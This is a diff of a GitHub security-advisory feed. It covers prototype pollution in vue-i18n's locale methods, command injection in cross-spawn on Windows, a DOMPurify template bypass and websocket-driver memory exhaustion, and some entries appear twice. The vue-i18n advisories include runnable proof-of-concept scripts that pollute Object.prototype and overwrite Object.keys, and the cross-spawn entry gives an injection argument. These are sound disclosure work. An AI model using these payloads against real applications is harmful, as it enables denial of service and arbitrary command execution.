+<p>Depending on the application and its dependencies, this can lead to denial of service, bypassed checks, or worse through prototype pollution gadgets.</p>
+<h3 id="workarounds">Workarounds</h3>
+<p>If you cannot upgrade yet, for example because you are on v7 to v10 or use <code>vue-i18n-bridge</code>:</p>
+<ul>
+<li>Check the locale against the locales your application supports before passing it to these methods, including <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</li>
+<li>Do not pass untrusted objects as the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>.</li>
+</ul>
+<pre><code class="language-js">const SUPPORTED_LOCALES = ['en', 'ja']
+
+if (SUPPORTED_LOCALES.includes(lang)) {
+  i18n.global.mergeLocaleMessage(lang, messages)
+}
+</code></pre>
+<h3 id="patches">Patches</h3>
+<p>TBD: fixed in the v11 and v12 alpha releases of <code>vue-i18n</code>, <code>petite-vue-i18n</code> and <code>@intlify/vue-i18n-core</code>. The fix also covers <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</p>
+<p>v7 to v10 and <code>vue-i18n-bridge</code> are no longer supported and will not be fixed. Please migrate to v11.</p>
+<h3 id="related">Related</h3>
+<ul>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Prototype_Pollution_Prevention_Cheat_Sheet.html">OWASP Prototype Pollution Prevention Cheat Sheet</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-hjwq-mjwj-4x6c">GHSA-hjwq-mjwj-4x6c</a> (CVE-2024-52810): prototype pollution in <code>deepCopy()</code> through its source</li>
+</ul>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144409">https://nvd.nist.gov/vuln/detail/CVE-2026-144409</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/pull/2681">https://github.com/intlify/vue-i18n/pull/2681</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94">https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9">https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v11.4.14">https://github.com/intlify/vue-i18n/releases/tag/v11.4.14</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5">https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5</a></li>
+<li><a href="https://github.com/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-mp7h-j8pr-w35w</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-04T21:24:58.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[vue-i18n] Vue I18n: Prototype Pollution via the `locale` argument of `mergeLocaleMessage`, `mergeDateTimeFormat` and `mergeNumberFormat`]]></title>
+        <id>https://github.com/advisories/GHSA-mp7h-j8pr-w35w</id>
+        <link href="https://github.com/advisories/GHSA-mp7h-j8pr-w35w"/>
+        <updated>2026-12-04T21:25:00.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p>In vue-i18n v9 and later, <code>mergeLocaleMessage()</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> look up the entry to merge into with <code>container[locale]</code>. When the locale is the name of a property inherited from <code>Object.prototype</code>, this lookup returns a built-in object, and the methods write into it:</p>
+<ul>
+<li>With <code>'__proto__'</code>, all three methods write into <code>Object.prototype</code>.</li>
+<li>With <code>'constructor'</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into the global <code>Object</code>. A format with a key such as <code>keys</code> replaces <code>Object.keys</code>.</li>
+<li>With the names of most other <code>Object.prototype</code> methods, such as <code>'toString'</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into those built-in functions.</li>
+</ul>
+<p><code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> do not write into built-in objects, but with <code>'__proto__'</code> they replace the prototype of the container: the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> object passed to <code>createI18n()</code> or <code>useI18n()</code>, which vue-i18n uses as is, without copying. The given object then supplies messages or formats for locales that have none of their own, in every instance that uses the same object.</p>
+<p>An application that passes an untrusted value as the locale (for example, one taken from a URL parameter, a cookie or the <code>Accept-Language</code> header) lets an attacker pollute the global prototype chain, modify built-in objects, or inject messages. <code>useI18n({ useScope: 'global' })</code> passes the keys of its <code>messages</code>, <code>datetimeFormats</code> and <code>numberFormats</code> options to these methods as locales, so untrusted keys there (for example, from <code>JSON.parse</code>) have the same effect.</p>
+<p>This affects the methods of the global and local composers (<code>i18n.global</code>, <code>useI18n()</code>) and of the Legacy API <code>VueI18n</code> instance (v9 to v11), in server-side rendering and in the browser. Stable releases of <code>petite-vue-i18n</code> have no datetime or number format APIs, so only <code>mergeLocaleMessage()</code> and <code>setLocaleMessage()</code> with <code>'__proto__'</code> apply there.</p>
+<p>vue-i18n v7 and v8 (for Vue 2) and <code>vue-i18n-bridge</code> are also affected:</p>
+<ul>
+<li>From vue-i18n 7.0.2, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into built-in objects, and so does <code>mergeLocaleMessage()</code> up to 8.15.2.</li>
+<li>From vue-i18n 7.0.0 to 7.6.0, <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> with <code>'__proto__'</code> replace the prototype of the container, as described above. In 7.0.0 and 7.0.1, <code>mergeLocaleMessage()</code> with <code>'__proto__'</code> does the same.</li>
+<li><code>vue-i18n-bridge</code> is affected through <code>mergeDateTimeFormat()</code>, <code>mergeNumberFormat()</code> and the three setters.</li>
+</ul>
+<h3 id="details">Details</h3>
+<p>The three methods look up the object to merge into with <code>container[locale]</code>, and then copy into it (<a href="https://github.com/intlify/vue-i18n/blob/v11.4.13/packages/vue-i18n-core/src/composer.ts#L2532-L2592">composer.ts in v11.4.13</a>):</p>
+<pre><code class="language-ts">function mergeLocaleMessage(locale, message) {
+  _messages.value[locale] = _messages.value[locale] || {}
+  // ...
+  deepCopy(message, _messages.value[locale])
+}
+
+function mergeDateTimeFormat(locale, format) {
+  _datetimeFormats.value[locale] = assign(_datetimeFormats.value[locale] || {}, format)
+  // ...
+}
+
+function mergeNumberFormat(locale, format) {
+  _numberFormats.value[locale] = assign(_numberFormats.value[locale] || {}, format)
+  // ...
+}
+</code></pre>
+<p>The containers are ordinary objects, so <code>container[locale]</code> also finds properties inherited from <code>Object.prototype</code>:</p>
+<ul>
+<li>For <code>'__proto__'</code>, the lookup goes through the <code>__proto__</code> accessor and returns <code>Object.prototype</code>. <code>deepCopy()</code> and <code>assign()</code> (<code>Object.assign</code>) then copy the given keys onto <code>Object.prototype</code>. <code>deepCopy()</code> skips <code>__proto__</code> keys in its source (the fix for CVE-2024-52810), but it does not check its destination.</li>
+<li>For <code>'constructor'</code>, the lookup returns the global <code>Object</code>, and <code>assign()</code> copies the given keys onto it. For <code>'toString'</code>, <code>'valueOf'</code> and most other methods of <code>Object.prototype</code>, it returns that built-in function. When the containers are Vue reactive proxies, as in the browser, Vue 3.2.46 and later return their own wrapper for <code>'hasOwnProperty'</code>, so that name writes into the wrapper instead. <code>mergeLocaleMessage()</code> throws <code>Invalid value</code> for these names, because <code>deepCopy()</code> throws when its destination is not an object.</li>
+</ul>
+<p><code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> assign with <code>container[locale] = value</code>. For <code>'__proto__'</code>, this calls the <code>__proto__</code> setter, which replaces the prototype of the container with the given object. The container is the object the application passed in, so every instance that uses the same object sees the change.</p>
+<p>v7, and v8 up to 8.3.0, merge with <code>Vue.util.extend(this._vm.dateTimeFormats[locale] || {}, format)</code>, and 8.3.1 and later with <code>merge(this._vm.dateTimeFormats[locale] || {}, format)</code> (the same for number formats). Both write into their first argument. From 7.0.2 to 8.15.2, <code>mergeLocaleMessage()</code> also merges into <code>this._vm.messages[locale] || {}</code>; 8.15.3 changed it to merge into a new object. Up to 7.6.0, the setters assign with <code>this._vm.messages[locale] = message</code> and so on; 7.7.0 changed them to <code>this._vm.$set()</code>. <code>vue-i18n-bridge</code> uses the composer above, but its <code>mergeLocaleMessage()</code> passes the call to the vue-i18n v8 instance it wraps before copying, and that instance stores a new object for the locale, so only the other methods are affected.</p>
+<h3 id="poc">PoC</h3>
+<p><code>'__proto__'</code> with <code>mergeLocaleMessage()</code>:</p>
+<pre><code class="language-bash">npm install vue-i18n@11.4.13 vue
+node poc.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  {}
+After Attack:  {"pollutedKey":123}
+</code></pre>
+<pre><code class="language-js">// poc.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({ legacy: false, locale: 'en', messages: { en: {} } })
+
+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+const lang = '__proto__'
+
+console.log('Before Attack: ', JSON.stringify({}.__proto__))
+i18n.global.mergeLocaleMessage(lang, { pollutedKey: 123 })
+console.log('After Attack: ', JSON.stringify({}.__proto__))
+
+delete Object.prototype.pollutedKey
+</code></pre>
+<p><code>mergeDateTimeFormat('__proto__', format)</code> and <code>mergeNumberFormat('__proto__', format)</code> pollute <code>Object.prototype</code> in the same way.</p>
+<p><code>'constructor'</code> with <code>mergeDateTimeFormat()</code>:</p>
+<pre><code class="language-bash">node poc-constructor.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  function
+After Attack:  object
+TypeError: Object.keys is not a function
+</code></pre>
+<pre><code class="language-js">// poc-constructor.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({ legacy: false, locale: 'en', messages: { en: {} } })
+
+// e.g. a locale taken from a URL parameter such as `?lang=constructor`
+const lang = 'constructor'
+
+console.log('Before Attack: ', typeof Object.keys)
+i18n.global.mergeDateTimeFormat(lang, { keys: { year: 'numeric' } })
+console.log('After Attack: ', typeof Object.keys)
+
+try {
+  Object.keys({})
+} catch (error) {
+  console.log(String(error))
+}
+</code></pre>
+<p><code>mergeNumberFormat('constructor', format)</code> has the same effect.</p>
+<p><code>'__proto__'</code> with <code>setLocaleMessage()</code>:</p>
+<pre><code class="language-bash">node poc-set.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  hello
+After Attack:  injected
+</code></pre>
+<pre><code class="language-js">// poc-set.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({
+  legacy: false,
+  locale: 'ja',
+  fallbackLocale: 'en',
+  missingWarn: false,
+  fallbackWarn: false,
+  messages: { en: { hello: 'hello' } }
+})
+
+console.log('Before Attack: ', i18n.global.t('hello'))
+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+i18n.global.setLocaleMessage('__proto__', { ja: { hello: 'injected' } })
+console.log('After Attack: ', i18n.global.t('hello'))
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Applications are affected when an attacker can control the <code>locale</code> argument of these methods, or the keys of the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>. For example, an application that loads messages for the locale in the URL:</p>
+<pre><code class="language-js">// e.g. /:lang/... routes
+const lang = route.params.lang // attacker-controlled
+const messages = await fetch(`/api/messages/${lang}`).then(res =&gt; res.json())
+i18n.global.mergeLocaleMessage(lang, messages)
+</code></pre>
+<ul>
+<li>With <code>'__proto__'</code>, the keys of the merged object end up on <code>Object.prototype</code>, even when the attacker does not control that object. Almost every object in the page inherits them, and during server-side rendering, so does every later request in the same process.</li>
+<li>With <code>'constructor'</code> (<code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code>, and in vue-i18n 7.0.2 to 8.15.2 also <code>mergeLocaleMessage()</code>), the keys of the merged object end up on the global <code>Object</code>. If the attacker also controls that object, they can replace methods such as <code>Object.keys</code> and break the page or the server process.</li>
+<li>With other names, such as <code>'toString'</code>, the keys of the merged object end up on that built-in function. If the attacker also controls that object, they can, for example, shadow <code>Object.prototype.toString.call</code>, which Vue and vue-i18n use, and break the page or the server process.</li>
+<li>With <code>'__proto__'</code>, the setters let the given object supply messages or formats for locales that have none of their own, in every instance that shares the same <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> object. During server-side rendering, this can include later requests from other users.</li>
+</ul>
+<p>Depending on the application and its dependencies, this can lead to denial of service, bypassed checks, or worse through prototype pollution gadgets.</p>
+<h3 id="workarounds">Workarounds</h3>
+<p>If you cannot upgrade yet, for example because you are on v7 to v10 or use <code>vue-i18n-bridge</code>:</p>
+<ul>
+<li>Check the locale against the locales your application supports before passing it to these methods, including <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</li>
+<li>Do not pass untrusted objects as the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>.</li>
+</ul>
+<pre><code class="language-js">const SUPPORTED_LOCALES = ['en', 'ja']
+
+if (SUPPORTED_LOCALES.includes(lang)) {
+  i18n.global.mergeLocaleMessage(lang, messages)
+}
+</code></pre>
+<h3 id="patches">Patches</h3>
+<p>TBD: fixed in the v11 and v12 alpha releases of <code>vue-i18n</code>, <code>petite-vue-i18n</code> and <code>@intlify/vue-i18n-core</code>. The fix also covers <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</p>
+<p>v7 to v10 and <code>vue-i18n-bridge</code> are no longer supported and will not be fixed. Please migrate to v11.</p>
+<h3 id="related">Related</h3>
+<ul>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Prototype_Pollution_Prevention_Cheat_Sheet.html">OWASP Prototype Pollution Prevention Cheat Sheet</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-hjwq-mjwj-4x6c">GHSA-hjwq-mjwj-4x6c</a> (CVE-2024-52810): prototype pollution in <code>deepCopy()</code> through its source</li>
+</ul>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144409">https://nvd.nist.gov/vuln/detail/CVE-2026-144409</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/pull/2681">https://github.com/intlify/vue-i18n/pull/2681</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94">https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9">https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v11.4.14">https://github.com/intlify/vue-i18n/releases/tag/v11.4.14</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5">https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5</a></li>
+<li><a href="https://github.com/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-mp7h-j8pr-w35w</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-04T21:24:58.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[cross-spawn] cross-spawn: Command injection on Windows when the command is not a plain program name or path]]></title>
+        <id>https://github.com/advisories/GHSA-w3gc-668g-rf8f</id>
+        <link href="https://github.com/advisories/GHSA-w3gc-668g-rf8f"/>
+        <updated>2026-12-04T19:52:52.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
+<p>On Windows, cross-spawn runs commands that aren't executables, such as batch files (<code>.bat</code> and <code>.cmd</code>), through <code>cmd.exe</code>, and escapes their arguments for it. Batch files need a stricter escaping, because <code>cmd.exe</code> parses their arguments a second time. 7.1.0 and 6.0.7 fixed that escaping (<a href="https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-ghv9-86vm-4v8m">GHSA-ghv9-86vm-4v8m</a>), but it only applies when cross-spawn detects that the command is a batch file.</p>
+<p>The detection could be bypassed when the command isn't written as a plain program name or path, while <code>cmd.exe</code> still runs a batch file:</p>
+<ul>
+<li>the command contains double quotes, e.g. <code>spawn('"tool.bat"', args)</code> or <code>spawn('"tool"', args)</code>;</li>
+<li>the command contains a space, tab, <code>,</code>, <code>;</code> or <code>=</code>, where <code>cmd.exe</code> ends the command name, e.g. <code>spawn('npm install', args)</code>, which runs <code>npm.cmd</code>;</li>
+<li>the command ends with a tab or other whitespace;</li>
+<li>the <code>PATHEXT</code> passed in <code>options.env</code> makes <code>cmd.exe</code> find a batch file that the parent's <code>PATHEXT</code> doesn't.</li>
+</ul>
+<p>In those cases the arguments were escaped for a regular program, and an argument such as <code>"&amp;calc</code> could run arbitrary commands.</p>
+<p>Applications are affected if they run on Windows, pass a command in one of these forms, and pass untrusted input as arguments.</p>
+<h3 id="patches">Patches</h3>
+<p>Fixed in 7.1.1 and 6.0.8. The command is now always quoted when it runs through <code>cmd.exe</code>, so <code>cmd.exe</code> treats it as a single name. Double quotes are removed from it first, since Windows file names can't contain them, and it's looked up with the child's <code>PATHEXT</code>. As a consequence, the command must be the name or path of a single program, as documented: <code>spawn('npm install')</code> now fails with <code>ENOENT</code>, like on other platforms.</p>
+<p>Versions before 6.0.0 are not maintained and won't be fixed. Upgrade to 7.1.1, or force it with <code>overrides</code> in <code>package.json</code>.</p>
+<h3 id="workarounds">Workarounds</h3>
+<p>Pass the program as the command and its arguments in <code>args</code>, without quotes, e.g. <code>spawn('npm', ['install', ...])</code>, and don't set <code>PATHEXT</code> in <code>options.env</code>.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-w3gc-668g-rf8f">https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-w3gc-668g-rf8f</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-137197">https://nvd.nist.gov/vuln/detail/CVE-2026-137197</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/pull/196">https://github.com/moxystudio/node-cross-spawn/pull/196</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/pull/197">https://github.com/moxystudio/node-cross-spawn/pull/197</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/commit/4a15965b05415e9f817315206771b25558804b16">https://github.com/moxystudio/node-cross-spawn/commit/4a15965b05415e9f817315206771b25558804b16</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/commit/d0ead352a7380492cbb0f6548fa86f19448323c9">https://github.com/moxystudio/node-cross-spawn/commit/d0ead352a7380492cbb0f6548fa86f19448323c9</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.8">https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.8</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.1">https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.1</a></li>
+<li><a href="https://github.com/advisories/GHSA-w3gc-668g-rf8f">https://github.com/advisories/GHSA-w3gc-668g-rf8f</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-w3gc-668g-rf8f</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-04T19:52:52.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[cross-spawn] cross-spawn: Command injection on Windows when the command is not a plain program name or path]]></title>
+        <id>https://github.com/advisories/GHSA-w3gc-668g-rf8f</id>
+        <link href="https://github.com/advisories/GHSA-w3gc-668g-rf8f"/>
+        <updated>2026-12-04T19:52:52.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
+<p>On Windows, cross-spawn runs commands that aren't executables, such as batch files (<code>.bat</code> and <code>.cmd</code>), through <code>cmd.exe</code>, and escapes their arguments for it. Batch files need a stricter escaping, because <code>cmd.exe</code> parses their arguments a second time. 7.1.0 and 6.0.7 fixed that escaping (<a href="https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-ghv9-86vm-4v8m">GHSA-ghv9-86vm-4v8m</a>), but it only applies when cross-spawn detects that the command is a batch file.</p>
+<p>The detection could be bypassed when the command isn't written as a plain program name or path, while <code>cmd.exe</code> still runs a batch file:</p>
+<ul>
+<li>the command contains double quotes, e.g. <code>spawn('"tool.bat"', args)</code> or <code>spawn('"tool"', args)</code>;</li>
+<li>the command contains a space, tab, <code>,</code>, <code>;</code> or <code>=</code>, where <code>cmd.exe</code> ends the command name, e.g. <code>spawn('npm install', args)</code>, which runs <code>npm.cmd</code>;</li>
+<li>the command ends with a tab or other whitespace;</li>
+<li>the <code>PATHEXT</code> passed in <code>options.env</code> makes <code>cmd.exe</code> find a batch file that the parent's <code>PATHEXT</code> doesn't.</li>
+</ul>
+<p>In those cases the arguments were escaped for a regular program, and an argument such as <code>"&amp;calc</code> could run arbitrary commands.</p>
+<p>Applications are affected if they run on Windows, pass a command in one of these forms, and pass untrusted input as arguments.</p>
+<h3 id="patches">Patches</h3>
+<p>Fixed in 7.1.1 and 6.0.8. The command is now always quoted when it runs through <code>cmd.exe</code>, so <code>cmd.exe</code> treats it as a single name. Double quotes are removed from it first, since Windows file names can't contain them, and it's looked up with the child's <code>PATHEXT</code>. As a consequence, the command must be the name or path of a single program, as documented: <code>spawn('npm install')</code> now fails with <code>ENOENT</code>, like on other platforms.</p>
+<p>Versions before 6.0.0 are not maintained and won't be fixed. Upgrade to 7.1.1, or force it with <code>overrides</code> in <code>package.json</code>.</p>
+<h3 id="workarounds">Workarounds</h3>
+<p>Pass the program as the command and its arguments in <code>args</code>, without quotes, e.g. <code>spawn('npm', ['install', ...])</code>, and don't set <code>PATHEXT</code> in <code>options.env</code>.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-w3gc-668g-rf8f">https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-w3gc-668g-rf8f</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-137197">https://nvd.nist.gov/vuln/detail/CVE-2026-137197</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/pull/196">https://github.com/moxystudio/node-cross-spawn/pull/196</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/pull/197">https://github.com/moxystudio/node-cross-spawn/pull/197</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/commit/4a15965b05415e9f817315206771b25558804b16">https://github.com/moxystudio/node-cross-spawn/commit/4a15965b05415e9f817315206771b25558804b16</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/commit/d0ead352a7380492cbb0f6548fa86f19448323c9">https://github.com/moxystudio/node-cross-spawn/commit/d0ead352a7380492cbb0f6548fa86f19448323c9</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.8">https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.8</a></li>
+<li><a href="https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.1">https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.1</a></li>
+<li><a href="https://github.com/advisories/GHSA-w3gc-668g-rf8f">https://github.com/advisories/GHSA-w3gc-668g-rf8f</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-w3gc-668g-rf8f</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-04T19:52:52.000Z</published>
+    </entry>
     <entry>
         <title type="html"><![CDATA[[cross-spawn] cross-spawn: Argument injection on Windows via backslashes before a double quote]]></title>
         <id>https://github.com/advisories/GHSA-m6qr-m48x-3xhh</id>
@@ -1032,627 +2516,5 @@ EXECUTED: ng
         </author>
         <category label="severity" term="MODERATE"/>
         <published>2026-12-03T18:07:54.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[dompurify] Duplicate Advisory: SAFE_FOR_TEMPLATES bypass: template expressions reassemble when sanitized output is reparsed (nested <form> and orphaned end tags)]]></title>
-        <id>https://github.com/advisories/GHSA-94h2-9755-qfgp</id>
-        <link href="https://github.com/advisories/GHSA-94h2-9755-qfgp"/>
-        <updated>2026-12-03T18:07:32.000Z</updated>
-        <content type="html"><![CDATA[<h2 id="duplicate-advisory">Duplicate Advisory</h2>
-<p>This advisory has been withdrawn because it is a duplicate of&nbsp;GHSA-qm7q-q8h9-jg8q. This link is maintained to preserve external references.</p>
-<h2 id="original-description">Original Description</h2>
-<p>DOMPurify before 3.4.18 contains a SAFE_FOR_TEMPLATES bypass that allows attackers to smuggle template expressions past sanitization using nested form elements or orphaned end tags. When the sanitized output is reparsed via innerHTML, split braces merge into live {{...}} expressions that Vue or AngularJS evaluate, executing attacker JavaScript in victims' browsers.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/cure53/DOMPurify/security/advisories/GHSA-qm7q-q8h9-jg8q">https://github.com/cure53/DOMPurify/security/advisories/GHSA-qm7q-q8h9-jg8q</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-140391">https://nvd.nist.gov/vuln/detail/CVE-2026-140391</a></li>
-<li><a href="https://www.vulncheck.com/advisories/dompurify-before-3.4.18-safe-for-templates-bypass-leading-to-xss">https://www.vulncheck.com/advisories/dompurify-before-3.4.18-safe-for-templates-bypass-leading-to-xss</a></li>
-<li><a href="https://github.com/advisories/GHSA-94h2-9755-qfgp">https://github.com/advisories/GHSA-94h2-9755-qfgp</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-94h2-9755-qfgp</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-01T15:31:23.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[websocket-driver] websocket-driver: Memory exhaustion triggered by small fragment frames holding long-lived references to TCP reads]]></title>
-        <id>https://github.com/advisories/GHSA-j7r2-xppq-m353</id>
-        <link href="https://github.com/advisories/GHSA-j7r2-xppq-m353"/>
-        <updated>2026-12-03T02:45:04.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>With the default configuration options, an unauthenticated remote client is able to force the server to retain large <code>Buffer</code> objects in memory far longer than necessary, by sending it a series of small fragment frames embedded in larger chunks of TCP input. This can cause substantial memory inflation and lead to the server running out of memory and crashing.</p>
-<h3 id="details">Details</h3>
-<p><code>websocket-driver</code> handles incoming TCP input via a <code>pipe()</code> call that feeds <code>Buffer</code> objects read from a TCP stream into the driver. A class named <code>StreamReader</code> stores the sequence of received buffers in an array and its <code>read(length)</code> method is used by the parser to consume arbitrary-sized chunks of the input stream.</p>
-<p>If the requested <code>length</code> is smaller than the length of the first <code>Buffer</code> in the input queue, the <code>Buffer.slice()</code> method is used to take a reference to a slice of that <code>Buffer</code> without copying it. Since <code>slice()</code> takes a reference to the source <code>Buffer</code>, the source is not garbage collected until all slices taken from it are dropped.</p>
-<p>A client can abuse this by embedding a 1-byte fragmented message frame in a larger chunk of TCP input, for example a long sequence of pong frames. The parser will take a 4-byte slice for the frame mask and a 1-byte slice for the frame payload, and these slices will internally reference the original TCP read input. Since the fragments are buffered indefinitely until either the message is completed or the total of the 1-byte fragments exceeds <code>maxLength</code>, the client can make the server keep live references to the original TCP inputs long after it needs them. This substantially inflates the amount of memory the server is using and may lead to it crashing.</p>
-<p>As of version 0.8.1, the parser does compact the buffered message fragments once 1,000,000 fragments are received, so the client is able to make the server retain up to 1,000,000 TCP read inputs before this limit is reached. Before version 0.8.1, this compaction limit does not exist and the server will buffer fragments until their length totals <code>maxLength</code>.</p>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<p>This server uses <code>websocket-driver</code> to handle incoming connections, and periodically logs the amount of array buffer memory it is using:</p>
-<pre><code class="language-js">const net = require('net')
-const websocket = require('websocket-driver')
-
-const server = net.createServer((connection) =&gt; {
-  const driver = websocket.server()
-
-  driver.on('connect', () =&gt; {
-    if (websocket.isWebSocket(driver)) driver.start()
-  })
-
-  driver.on('close', () =&gt; connection.end())
-  connection.pipe(driver.io).pipe(connection)
-})
-
-server.listen(5107, '127.0.0.1')
-
-setInterval(() =&gt; {
-  const MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)
